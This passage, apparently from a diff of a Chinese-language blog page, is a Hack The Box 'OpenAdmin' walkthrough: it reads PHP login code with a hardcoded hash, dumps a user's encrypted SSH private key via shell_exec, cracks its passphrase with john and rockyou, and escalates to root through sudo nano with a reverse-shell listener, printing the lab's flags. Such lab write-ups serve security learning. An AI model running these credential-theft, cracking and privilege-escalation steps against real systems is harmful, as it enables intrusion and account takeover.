class="string">&quot;/index.php&quot;</span> <span class="attr">method</span> = <span class="string">&quot;post&quot;</span>&gt;</span></span><br><span class="line">            <span class="tag">&lt;<span class="name">h4</span> <span class="attr">class</span> = <span class="string">&quot;form-signin-heading&quot;</span>&gt;</span><span class="tag">&lt;/<span class="name">h4</span>&gt;</span></span><br><span class="line">            <span class="tag">&lt;<span class="name">input</span> <span class="attr">type</span> = <span class="string">&quot;text&quot;</span> <span class="attr">class</span> = <span class="string">&quot;form-control&quot;</span></span></span><br><span class="line"><span class="tag">               <span class="attr">name</span> = <span class="string">&quot;username&quot;</span></span></span><br><span class="line"><span class="tag">               <span class="attr">required</span> <span class="attr">autofocus</span>&gt;</span><span class="tag">&lt;/<span class="name">br</span>&gt;</span></span><br><span class="line">            <span class="tag">&lt;<span class="name">input</span> <span class="attr">type</span> = <span class="string">&quot;password&quot;</span> <span class="attr">class</span> = <span class="string">&quot;form-control&quot;</span></span></span><br><span class="line"><span class="tag">               <span class="attr">name</span> = <span class="string">&quot;password&quot;</span> <span class="attr">required</span>&gt;</span></span><br><span class="line">            <span class="tag">&lt;<span class="name">button</span> <span class="attr">class</span> = <span class="string">&quot;btn btn-lg btn-primary btn-block&quot;</span> <span class="attr">type</span> = <span class="string">&quot;submit&quot;</span></span></span><br><span class="line"><span class="tag">               <span class="attr">name</span> = <span class="string">&quot;login&quot;</span>&gt;</span>Login<span class="tag">&lt;/<span class="name">button</span>&gt;</span></span><br><span class="line">         <span class="tag">&lt;/<span class="name">form</span>&gt;</span></span><br><span class="line"></span><br><span class="line">      <span class="tag">&lt;/<span class="name">div</span>&gt;</span></span><br><span class="line"></span><br><span class="line">   <span class="tag">&lt;/<span class="name">body</span>&gt;</span></span><br><span class="line"><span class="tag">&lt;/<span class="name">html</span>&gt;</span></span><br></pre></td></tr></table></figure>
+
+<p>发现这是一个新的登陆页面，存在index.php文件，于是搜索index.php文件，查找文件源码所在位置：</p>
+<figure class="highlight sh"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">jimmy@openadmin:~$ find / -name  <span class="string">&quot;index.php&quot;</span>  2&gt;/dev/null</span><br></pre></td></tr></table></figure>
+<p>响应如下：</p>
+<figure class="highlight sh"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br></pre></td><td class="code"><pre><span class="line">/var/www/internal/index.php</span><br><span class="line">/var/www/html/sierra/vendors/revolution/js/extensions/source/index.php</span><br><span class="line">/var/www/html/sierra/vendors/revolution/js/extensions/index.php</span><br><span class="line">/var/www/html/sierra/vendors/revolution/js/source/index.php</span><br><span class="line">/var/www/html/sierra/vendors/revolution/js/index.php</span><br><span class="line">/var/www/html/sierra/vendors/revolution/assets/svg/index.php</span><br><span class="line">/var/www/html/sierra/vendors/revolution/css/index.php</span><br><span class="line">/var/www/html/sierra/vendors/revolution/fonts/pe-icon-7-stroke/css/index.php</span><br><span class="line">/var/www/html/sierra/vendors/revolution/fonts/pe-icon-7-stroke/fonts/index.php</span><br><span class="line">/var/www/html/sierra/vendors/revolution/fonts/pe-icon-7-stroke/index.php</span><br><span class="line">/var/www/html/sierra/vendors/revolution/fonts/revicons/index.php</span><br><span class="line">/var/www/html/sierra/vendors/revolution/fonts/font-awesome/index.php</span><br><span class="line">/var/www/html/sierra/vendors/revolution/fonts/index.php</span><br><span class="line">/var/www/html/sierra/vendors/revolution/index.php</span><br></pre></td></tr></table></figure>
+<p>留意到一个不再html中的index.php，应该就是这个，查看如下：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br><span class="line">62</span><br><span class="line">63</span><br><span class="line">64</span><br><span class="line">65</span><br><span class="line">66</span><br><span class="line">67</span><br><span class="line">68</span><br><span class="line">69</span><br><span class="line">70</span><br><span class="line">71</span><br><span class="line">72</span><br><span class="line">73</span><br><span class="line">74</span><br><span class="line">75</span><br><span class="line">76</span><br><span class="line">77</span><br><span class="line">78</span><br><span class="line">79</span><br><span class="line">80</span><br><span class="line">81</span><br><span class="line">82</span><br><span class="line">83</span><br><span class="line">84</span><br><span class="line">85</span><br><span class="line">86</span><br><span class="line">87</span><br><span class="line">88</span><br><span class="line">89</span><br><span class="line">90</span><br><span class="line">91</span><br><span class="line">92</span><br><span class="line">93</span><br><span class="line">94</span><br><span class="line">95</span><br><span class="line">96</span><br><span class="line">97</span><br><span class="line">98</span><br><span class="line">99</span><br><span class="line">100</span><br><span class="line">101</span><br><span class="line">102</span><br><span class="line">103</span><br><span class="line">104</span><br><span class="line">105</span><br><span class="line">106</span><br><span class="line">107</span><br><span class="line">108</span><br><span class="line">109</span><br><span class="line">110</span><br><span class="line">111</span><br><span class="line">112</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta">&lt;?php</span></span><br><span class="line">   <span class="title function_ invoke__">ob_start</span>();</span><br><span class="line">   <span class="title function_ invoke__">session_start</span>();</span><br><span class="line"><span class="meta">?&gt;</span></span><br><span class="line"></span><br><span class="line"><span class="meta">&lt;?</span></span><br><span class="line">   <span class="comment">// error_reporting(E_ALL);</span></span><br><span class="line">   <span class="comment">// ini_set(&quot;display_errors&quot;, 1);</span></span><br><span class="line"><span class="meta">?&gt;</span></span><br><span class="line"></span><br><span class="line">&lt;html lang = <span class="string">&quot;en&quot;</span>&gt;</span><br><span class="line"></span><br><span class="line">   &lt;head&gt;</span><br><span class="line">      &lt;title&gt;Tutorialspoint.com&lt;/title&gt;</span><br><span class="line">      &lt;link href = <span class="string">&quot;css/bootstrap.min.css&quot;</span> rel = <span class="string">&quot;stylesheet&quot;</span>&gt;</span><br><span class="line"></span><br><span class="line">      &lt;style&gt;</span><br><span class="line">         body &#123;</span><br><span class="line">            padding-top: <span class="number">40</span>px;</span><br><span class="line">            padding-bottom: <span class="number">40</span>px;</span><br><span class="line">            background-color: <span class="comment">#ADABAB;</span></span><br><span class="line">         &#125;</span><br><span class="line"></span><br><span class="line">         .form-signin &#123;</span><br><span class="line">            max-width: <span class="number">330</span>px;</span><br><span class="line">            padding: <span class="number">15</span>px;</span><br><span class="line">            margin: <span class="number">0</span> auto;</span><br><span class="line">            color: <span class="comment">#017572;</span></span><br><span class="line">         &#125;</span><br><span class="line"></span><br><span class="line">         .form-signin .form-signin-heading,</span><br><span class="line">         .form-signin .checkbox &#123;</span><br><span class="line">            margin-bottom: <span class="number">10</span>px;</span><br><span class="line">         &#125;</span><br><span class="line"></span><br><span class="line">         .form-signin .checkbox &#123;</span><br><span class="line">            font-weight: normal;</span><br><span class="line">         &#125;</span><br><span class="line"></span><br><span class="line">         .form-signin .form-control &#123;</span><br><span class="line">            position: relative;</span><br><span class="line">            height: auto;</span><br><span class="line">            -webkit-box-sizing: border-box;</span><br><span class="line">            -moz-box-sizing: border-box;</span><br><span class="line">            box-sizing: border-box;</span><br><span class="line">            padding: <span class="number">10</span>px;</span><br><span class="line">            font-size: <span class="number">16</span>px;</span><br><span class="line">         &#125;</span><br><span class="line"></span><br><span class="line">         .form-signin .form-control:focus &#123;</span><br><span class="line">            z-index: <span class="number">2</span>;</span><br><span class="line">         &#125;</span><br><span class="line"></span><br><span class="line">         .form-signin input[type=<span class="string">&quot;email&quot;</span>] &#123;</span><br><span class="line">            margin-bottom: -<span class="number">1</span>px;</span><br><span class="line">            border-bottom-right-radius: <span class="number">0</span>;</span><br><span class="line">            border-bottom-left-radius: <span class="number">0</span>;</span><br><span class="line">            border-color:<span class="comment">#017572;</span></span><br><span class="line">         &#125;</span><br><span class="line"></span><br><span class="line">         .form-signin input[type=<span class="string">&quot;password&quot;</span>] &#123;</span><br><span class="line">            margin-bottom: <span class="number">10</span>px;</span><br><span class="line">            border-top-left-radius: <span class="number">0</span>;</span><br><span class="line">            border-top-right-radius: <span class="number">0</span>;</span><br><span class="line">            border-color:<span class="comment">#017572;</span></span><br><span class="line">         &#125;</span><br><span class="line"></span><br><span class="line">         h2&#123;</span><br><span class="line">            text-align: center;</span><br><span class="line">            color: <span class="comment">#017572;</span></span><br><span class="line">         &#125;</span><br><span class="line">      &lt;/style&gt;</span><br><span class="line"></span><br><span class="line">   &lt;/head&gt;</span><br><span class="line">   &lt;body&gt;</span><br><span class="line"></span><br><span class="line">      &lt;h2&gt;Enter Username <span class="keyword">and</span> Password&lt;/h2&gt;</span><br><span class="line">      &lt;div <span class="class"><span class="keyword">class</span> = &quot;<span class="title">container</span> <span class="title">form</span>-<span class="title">signin</span>&quot;&gt;</span></span><br><span class="line"><span class="class">        &lt;<span class="title">h2</span> <span class="title">class</span>=&quot;<span class="title">featurette</span>-<span class="title">heading</span>&quot;&gt;<span class="title">Login</span> <span class="title">Restricted</span>.&lt;<span class="title">span</span> <span class="title">class</span>=&quot;<span class="title">text</span>-<span class="title">muted</span>&quot;&gt;&lt;/<span class="title">span</span>&gt;&lt;/<span class="title">h2</span>&gt;</span></span><br><span class="line"><span class="class">          &lt;?<span class="title">php</span></span></span><br><span class="line"><span class="class">            $<span class="title">msg</span> = &#x27;&#x27;;</span></span><br><span class="line"><span class="class"></span></span><br><span class="line"><span class="class">            <span class="title">if</span> (<span class="title">isset</span>($<span class="title">_POST</span>[&#x27;<span class="title">login</span>&#x27;]) &amp;&amp; !<span class="title">empty</span>($<span class="title">_POST</span>[&#x27;<span class="title">username</span>&#x27;]) &amp;&amp; !<span class="title">empty</span>($<span class="title">_POST</span>[&#x27;<span class="title">password</span>&#x27;])) </span>&#123;</span><br><span class="line">              <span class="keyword">if</span> (<span class="variable">$_POST</span>[<span class="string">&#x27;username&#x27;</span>] == <span class="string">&#x27;jimmy&#x27;</span> &amp;&amp; <span class="title function_ invoke__">hash</span>(<span class="string">&#x27;sha512&#x27;</span>,<span class="variable">$_POST</span>[<span class="string">&#x27;password&#x27;</span>]) == <span class="string">&#x27;00e302ccdcf1c60b8ad50ea50cf72b939705f49f40f0dc658801b4680b7d758eebdc2e9f9ba8ba3ef8a8bb9a796d34ba2e856838ee9bdde852b8ec3b3a0523b1&#x27;</span>) &#123;</span><br><span class="line">                  <span class="variable">$_SESSION</span>[<span class="string">&#x27;username&#x27;</span>] = <span class="string">&#x27;jimmy&#x27;</span>;</span><br><span class="line">                  <span class="title function_ invoke__">header</span>(<span class="string">&quot;Location: /main.php&quot;</span>);</span><br><span class="line">              &#125; <span class="keyword">else</span> &#123;</span><br><span class="line">                  <span class="variable">$msg</span> = <span class="string">&#x27;Wrong username or password.&#x27;</span>;</span><br><span class="line">              &#125;</span><br><span class="line">            &#125;</span><br><span class="line">         <span class="meta">?&gt;</span></span><br><span class="line">      &lt;/div&gt; &lt;!-- /container --&gt;</span><br><span class="line"></span><br><span class="line">      &lt;div <span class="class"><span class="keyword">class</span> = &quot;<span class="title">container</span>&quot;&gt;</span></span><br><span class="line"><span class="class"></span></span><br><span class="line"><span class="class">         &lt;<span class="title">form</span> <span class="title">class</span> = &quot;<span class="title">form</span>-<span class="title">signin</span>&quot; <span class="title">role</span> = &quot;<span class="title">form</span>&quot;</span></span><br><span class="line"><span class="class">            <span class="title">action</span> = &quot;&lt;?<span class="title">php</span> <span class="title">echo</span> <span class="title">htmlspecialchars</span>($<span class="title">_SERVER</span>[&#x27;<span class="title">PHP_SELF</span>&#x27;]);</span></span><br><span class="line"><span class="class">            ?&gt;&quot; <span class="title">method</span> = &quot;<span class="title">post</span>&quot;&gt;</span></span><br><span class="line"><span class="class">            &lt;<span class="title">h4</span> <span class="title">class</span> = &quot;<span class="title">form</span>-<span class="title">signin</span>-<span class="title">heading</span>&quot;&gt;&lt;?<span class="title">php</span> <span class="title">echo</span> $<span class="title">msg</span>; ?&gt;&lt;/<span class="title">h4</span>&gt;</span></span><br><span class="line"><span class="class">            &lt;<span class="title">input</span> <span class="title">type</span> = &quot;<span class="title">text</span>&quot; <span class="title">class</span> = &quot;<span class="title">form</span>-<span class="title">control</span>&quot;</span></span><br><span class="line"><span class="class">               <span class="title">name</span> = &quot;<span class="title">username</span>&quot;</span></span><br><span class="line"><span class="class">               <span class="title">required</span> <span class="title">autofocus</span>&gt;&lt;/<span class="title">br</span>&gt;</span></span><br><span class="line"><span class="class">            &lt;<span class="title">input</span> <span class="title">type</span> = &quot;<span class="title">password</span>&quot; <span class="title">class</span> = &quot;<span class="title">form</span>-<span class="title">control</span>&quot;</span></span><br><span class="line"><span class="class">               <span class="title">name</span> = &quot;<span class="title">password</span>&quot; <span class="title">required</span>&gt;</span></span><br><span class="line"><span class="class">            &lt;<span class="title">button</span> <span class="title">class</span> = &quot;<span class="title">btn</span> <span class="title">btn</span>-<span class="title">lg</span> <span class="title">btn</span>-<span class="title">primary</span> <span class="title">btn</span>-<span class="title">block</span>&quot; <span class="title">type</span> = &quot;<span class="title">submit</span>&quot;</span></span><br><span class="line"><span class="class">               <span class="title">name</span> = &quot;<span class="title">login</span>&quot;&gt;<span class="title">Login</span>&lt;/<span class="title">button</span>&gt;</span></span><br><span class="line"><span class="class">         &lt;/<span class="title">form</span>&gt;</span></span><br><span class="line"><span class="class"></span></span><br><span class="line"><span class="class">      &lt;/<span class="title">div</span>&gt;</span></span><br><span class="line"><span class="class"></span></span><br><span class="line"><span class="class">   &lt;/<span class="title">body</span>&gt;</span></span><br><span class="line"><span class="class">&lt;/<span class="title">html</span>&gt;</span></span><br></pre></td></tr></table></figure>
+<p>分析代码逻辑：如果用户名为jimmy，密码的sha512为”00e302ccdcf1c60b8ad50ea50cf72b939705f49f40f0dc658801b4680b7d758eebdc2e9f9ba8ba3ef8a8bb9a796d34ba2e856838ee9bdde852b8ec3b3a0523b1”，则设置session字段username的值为”jimmy”并跳转到main.php页面，查看main.php页面源码，如下：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta">&lt;?php</span> <span class="title function_ invoke__">session_start</span>(); <span class="keyword">if</span> (!<span class="keyword">isset</span> (<span class="variable">$_SESSION</span>[<span class="string">&#x27;username&#x27;</span>])) &#123; <span class="title function_ invoke__">header</span>(<span class="string">&quot;Location: /index.php&quot;</span>); &#125;;</span><br><span class="line"><span class="comment"># Open Admin Trusted</span></span><br><span class="line"><span class="comment"># OpenAdmin</span></span><br><span class="line"><span class="variable">$output</span> = <span class="title function_ invoke__">shell_exec</span>(<span class="string">&#x27;cat /home/joanna/.ssh/id_rsa&#x27;</span>);</span><br><span class="line"><span class="keyword">echo</span> <span class="string">&quot;&lt;pre&gt;<span class="subst">$output</span>&lt;/pre&gt;&quot;</span>;</span><br><span class="line"><span class="meta">?&gt;</span></span><br><span class="line">&lt;html&gt;</span><br><span class="line">&lt;h3&gt;Don<span class="string">&#x27;t forget your &quot;ninja&quot; password&lt;/h3&gt;</span></span><br><span class="line"><span class="string">Click here to logout &lt;a href=&quot;logout.php&quot; tite = &quot;Logout&quot;&gt;Session</span></span><br><span class="line"><span class="string">&lt;/html&gt;</span></span><br></pre></td></tr></table></figure>
+<p>main.php文件通过shell_exec函数读取”&#x2F;home&#x2F;joanna&#x2F;.ssh&#x2F;id_rsa”文件，如果拿到了用户的私钥，就可以爆破私钥的密码，然后通过私钥登陆系统。</p>
+<p><strong>端口转发，访问52846端口</strong></p>
+<figure class="highlight sh"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># my machine</span></span><br><span class="line">$ ssh jimmy@10.10.10.171 -L 2145:localhost:52846</span><br></pre></td></tr></table></figure>
+<p>然后访问本地的2145端口，可正常访问目标的52846端口</p>
+<p>查询”00e302ccdcf1c60b8ad50ea50cf72b939705f49f40f0dc658801b4680b7d758eebdc2e9f9ba8ba3ef8a8bb9a796d34ba2e856838ee9bdde852b8ec3b3a0523b1”的明文为“Revealed”</p>
+<p>登陆系统，拿到joanna用户的ssh私钥，如下：</p>
+<figure class="highlight dart"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br></pre></td><td class="code"><pre><span class="line">-----BEGIN RSA PRIVATE KEY-----</span><br><span class="line"><span class="title class_">Proc</span>-<span class="title class_">Type</span>: <span class="number">4</span>,ENCRYPTED</span><br><span class="line">DEK-<span class="title class_">Info</span>: AES-<span class="number">128</span>-CBC,2AF25344B8391A25A9B318F3FD767D6D</span><br><span class="line"></span><br><span class="line">kG0UYIcGyaxupjQqaS2e1HqbhwRLlNctW2HfJeaKUjWZH4usiD9AtTnIKVUOpZN8</span><br><span class="line">ad/<span class="title class_">StMWJ</span>+<span class="title class_">MkQ5MnAMJglQeUbRxcBP6</span>++<span class="title class_">Hh251jMcg8ygYcx1UMD03ZjaRuwcf0YO</span></span><br><span class="line"><span class="title class_">ShNbbx8Euvr2agjbF</span>+ytimDyWhoJXU+<span class="title class_">UpTD58L</span>+<span class="title class_">SIsZzal9U8f</span>+<span class="title class_">Txhgq9K2KQHBE</span></span><br><span class="line">6xaubNKhDJKs/6YJVEHtYyFbYSbtYt4lsoAyM8w+pTPVa3LRWnGykVR5g79b7lsJ</span><br><span class="line"><span class="title class_">ZnEPK07fJk8JCdb0wPnLNy9LsyNxXRfV3tX4MRcjOXYZnG2Gv8KEIeIXzNiD5</span>/<span class="title class_">Du</span></span><br><span class="line">y8byJ/3I3/<span class="title class_">EsqHphIHgD3UfvHy9naXc</span>/nLUup7s0+<span class="title class_">WAZ4AUx</span>/<span class="title class_">MJnJV2nN8o69JyI</span></span><br><span class="line">9z7V9E4q/aKCh/xpJmYLj7AmdVd4DlO0ByVdy0SJkRXFaAiSVNQJY8hRHzSS7+k4</span><br><span class="line">piC96HnJU+<span class="title class_">Z8</span>+1XbvzR93Wd3klRMO7EesIQ5KKNNU8PpT+0lv/dEVEppvIDE/8h/</span><br><span class="line">/<span class="title class_">U1cPvX9Aci0EUys3naB6pVW8i</span>/<span class="title class_">IY9B6Dx6W4JnnSUFsyhR63WNusk9QgvkiTikH</span></span><br><span class="line">40ZNca5xHPij8hvUR2v5jGM/8bvr/7QtJFRCmMkYp7FMUB0sQ1NLhCjTTVAFN/AZ</span><br><span class="line">fnWkJ5u+<span class="title class_">To0qzuPBWGpZsoZx5AbA4Xi00pqqekeLAli95mKKPecjUgpm</span>+wsx8epb</span><br><span class="line">9FtpP4aNR8LYlpKSDiiYzNiXEMQiJ9MSk9na10B5FFPsjr+yYEfMylPgogDpES80</span><br><span class="line"><span class="title class_">X1VZ</span>+<span class="title class_">N7S8ZP</span>+7djB22vQ+/pUQap3PdXEpg3v6S4bfXkYKvFkcocqs8IivdK1+<span class="title class_">UFg</span></span><br><span class="line"><span class="title class_">S33lgrCM4</span>/<span class="title class_">ZjXYP2bpuE5v6dPq</span>+hZvnmKkzcmT1C7YwK1XEyBan8flvIey/ur/4F</span><br><span class="line"><span class="title class_">FnonsEl16TZvolSt9RH</span>/19B7wfUHXXCyp9sG8iJGklZvteiJDG45A4eHhz8hxSzh</span><br><span class="line"><span class="title class_">Th5w5guPynFv610HJ6wcNVz2MyJsmTyi8WuVxZs8wxrH9kEzXYD</span>/<span class="title class_">GtPmcviGCexa</span></span><br><span class="line"><span class="title class_">RTKYbgVn4WkJQYncyC0R1Gv3O8bEigX4SYKqIitMDnixjM6xU0URbnT1</span>+8VdQH7Z</span><br><span class="line">uhJVn1fzdRKZhWWlT+d+oqIiSrvd6nWhttoJrjrAQ7YWGAm2MBdGA/<span class="title class_">MxlYJ9FNDr</span></span><br><span class="line">1kxuSODQNGtGnWZPieLvDkwotqZKzdOg7fimGRWiRv6yXo5ps3EJFuSU1fSCv2q2</span><br><span class="line"><span class="title class_">XGdfc8ObLC7s3KZwkYjG82tjMZU</span>+<span class="title class_">P5PifJh6N0PqpxUCxDqAfY</span>+<span class="title class_">RzcTcM</span>/<span class="title class_">SLhS79</span></span><br><span class="line">yPzCZH8uWIrjaNaZmDSPC/z+bWWJKuu4Y1GCXCqkWvwuaGmYeEnXDOxGupUchkrM</span><br><span class="line">+4R21WQ+eSaULd2PDzLClmYrplnpmbD7C7/ee6KDTl7JMdV25DM9a16JYOneRtMt</span><br><span class="line">qlNgzj0Na4ZNMyRAHEl1SF8a72umGO2xLWebDoYf5VSSSZYtCNJdwt3lF7I8+adt</span><br><span class="line">z0glMMmjR2L5c2HdlTUt5MgiY8+qkHlsL6M91c4diJoEXVh+8YpblAoogOHHBlQe</span><br><span class="line"><span class="title class_">K1I1cqiDbVE</span>/bmiERK+<span class="title class_">G4rqa0t7VQN6t2VWetWrGb</span>+<span class="title class_">Ahw</span>/iMKhpITWLWApA3k9EN</span><br><span class="line">-----END RSA PRIVATE KEY-----</span><br></pre></td></tr></table></figure>
+
+<p><strong>john破解id_rsa</strong><br>1.转换id_rsa为john可破解的格式：<code>root@kali:~# python /usr/share/john/ssh2john.py id_rsa &gt; id_rsa.txt</code></p>
+<p>2.使用字段破解：<code>john --format=SSH --wordlist=/usr/share/wordlists/rockyou.txt id_rsa.txt</code>，密码：<code>bloodninjas</code></p>
+<p><strong>通过id_rsa和私钥密码登陆ssh</strong><br>1.设置id_rsa文件权限：<code>chmod 600 joanna_id_rsa</code></p>
+<p>2.登陆：<code>ssh -i joanna_id_rsa joanna@10.10.10.171</code>，然后出现<code>Enter passphrase for key &#39;joanna_id_rsa&#39;:</code>的提示，输入id-rsa的密码”bloodninjas”即可登陆</p>
+<p>拿到user.txt：<code>c9b2cf07d40807e62af62660f0c81b5f</code></p>
+<h3 id="priv-root"><a href="#priv-root" class="headerlink" title="priv: root"></a>priv: root</h3><p>1.查看sudoers配置：<code>sudo -l</code>，发现<code>nano</code>，通过nano提权</p>
+<figure class="highlight sh"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">joanna@openadmin:~$ <span class="built_in">sudo</span> -l</span><br><span class="line">Matching Defaults entries <span class="keyword">for</span> joanna on openadmin:</span><br><span class="line">    env_reset, mail_badpass, secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin\:/snap/bin</span><br><span class="line"></span><br><span class="line">User joanna may run the following commands on openadmin:</span><br><span class="line">    (ALL) NOPASSWD: /bin/nano /opt/priv</span><br></pre></td></tr></table></figure>
+
+<p><strong>nano执行命令(mac)</strong><br><code>sudo /bin/nano /opt/priv</code>，然后进入nano编辑界面；键入：”control+R control+X”，然后进入如下界面：<br><img src="/HTB-Linux-OpenAdmin/htb_openadmin_nano_cmd.png" alt="htb_openadmin_nano_cmd.png"></p>
+<p>然后输入反弹shell命令，获得root的shell：</p>
+<figure class="highlight sh"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br></pre></td><td class="code"><pre><span class="line">nc -lv 4444</span><br><span class="line">root@openadmin:~# <span class="built_in">ls</span></span><br><span class="line"><span class="built_in">ls</span></span><br><span class="line">user.txt</span><br><span class="line">root@openadmin:~# <span class="built_in">cd</span> /root</span><br><span class="line"><span class="built_in">cd</span> /root</span><br><span class="line">root@openadmin:/root# <span class="built_in">ls</span></span><br><span class="line"><span class="built_in">ls</span></span><br><span class="line">root.txt</span><br><span class="line">root@openadmin:/root# <span class="built_in">cat</span> root.txt</span><br><span class="line"><span class="built_in">cat</span> root.txt</span><br><span class="line">2f907ed450b361b2c2bf4e8795d5b561</span><br></pre></td></tr></table></figure>
+
+    </div>
+
+    
+    
+    
+
+    <footer class="post-footer">
+          <div class="post-tags">
+              <a href="/tags/OpenNetAdmin-v18-1-1/" rel="tag"># OpenNetAdmin v18.1.1</a>
+              <a href="/tags/Password-Reuse/" rel="tag"># Password Reuse</a>
+              <a href="/tags/Local-Port-Exploit/" rel="tag"># Local Port Exploit</a>
+              <a href="/tags/Crack-id-rsa/" rel="tag"># Crack id_rsa</a>
+              <a href="/tags/sudo/" rel="tag"># sudo</a>
+          </div>
+
+        
+
+          <div class="post-nav">
+            <div class="post-nav-item">
+                <a href="/htb-windows-Forest.html" rel="prev" title="Htb-Windows-Forest">
+                  <i class="fa fa-angle-left"></i> Htb-Windows-Forest
+                </a>
+            </div>
+            <div class="post-nav-item">
+                <a href="/HTB-Linux-Traverxec.html" rel="next" title="HTB Linux Traverxec">
+                  HTB Linux Traverxec <i class="fa fa-angle-right"></i>
+                </a>
+            </div>
+          </div>
+    </footer>
+  </article>
+</div>
+
+
+
+
+
+
+    <div class="comments utterances-container"></div>
+</div>
+  </main>
+
+  <footer class="footer">
+    <div class="footer-inner">
+
+  <div class="copyright">
+    &copy; 2017 – 
+    <span itemprop="copyrightYear">2026</span>
+    <span class="with-love">
+      <i class="fa fa-heart"></i>
+    </span>
+    <span class="author" itemprop="copyrightHolder">owefsad</span>
+  </div>
+
+    </div>
+  </footer>
+
+  
+  <div class="toggle sidebar-toggle" role="button">
+    <span class="toggle-line"></span>
+    <span class="toggle-line"></span>
+    <span class="toggle-line"></span>
+  </div>
+  <div class="sidebar-dimmer"></div>
+  <div class="back-to-top" role="button" aria-label="返回顶部">
+    <i class="fa fa-arrow-up fa-lg"></i>
+    <span>0%</span>
+  </div>
+  <div class="reading-progress-bar"></div>
+
+<noscript>
+  <div class="noscript-warning">Theme NexT works best with JavaScript enabled</div>
+</noscript>
+<script class="next-config" data-name="utterances" type="application/json">{"enable":true,"repo":"owefsad/blog-comments","issue_term":"pathname","theme":"preferred-color-scheme"}</script>
+<script src="/js/third-party/comments/utterances.js" defer></script>
+<button id="theme-toggle" class="theme-toggle" type="button" aria-label="切换深色模式" aria-pressed="false">
+  <svg class="tt-sun" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" aria-hidden="true">
+    <circle cx="12" cy="12" r="4.2"/>
+    <path d="M12 2.6v2.2M12 19.2v2.2M2.6 12h2.2M19.2 12h2.2M5.1 5.1l1.6 1.6M17.3 17.3l1.6 1.6M18.9 5.1l-1.6 1.6M6.7 17.3l-1.6 1.6"/>
+  </svg>
+  <svg class="tt-moon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
+    <path d="M20.8 13.2A8.6 8.6 0 1 1 10.8 3.2a6.7 6.7 0 0 0 10 10z"/>
+  </svg>
+</button>
+<script class="theme-toggle-script">
+  (function () {
+    var root = document.documentElement;
+    var btn = document.getElementById('theme-toggle');
+    if (!btn) return;
+
+    function apply(mode) {
+      root.setAttribute('data-theme', mode);
+      root.style.colorScheme = mode;
+      btn.setAttribute('aria-pressed', mode === 'dark' ? 'true' : 'false');
+      btn.setAttribute('aria-label', mode === 'dark' ? '切换到浅色模式' : '切换到深色模式');
+    }
+
+    btn.addEventListener('click', function () {
+      var next = root.getAttribute('data-theme') === 'dark' ? 'light' : 'dark';
+      try { localStorage.setItem('site-theme', next); } catch (e) {}
+      apply(next);
+    });
+
+    var media = window.matchMedia('(prefers-color-scheme: dark)');
+    var onChange = function (e) {
+      var stored = null;
+      try { stored = localStorage.getItem('site-theme'); } catch (err) {}
+      if (!stored) apply(e.matches ? 'dark' : 'light');
+    };
+    if (media.addEventListener) media.addEventListener('change', onChange);
